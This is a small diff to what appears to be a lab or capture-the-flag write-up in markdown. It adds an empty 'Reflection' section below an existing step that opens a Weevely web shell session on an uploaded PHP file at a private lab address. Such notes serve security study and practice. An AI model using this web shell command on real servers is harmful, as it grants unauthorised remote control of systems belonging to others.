@@ -8,3 +8,8 @@
 
 ## Establish Weevely Session:
 * `weevely http://10.0.5.25/upload/chief.php PASSWORD`
+
+***
+
+## Reflection
+*
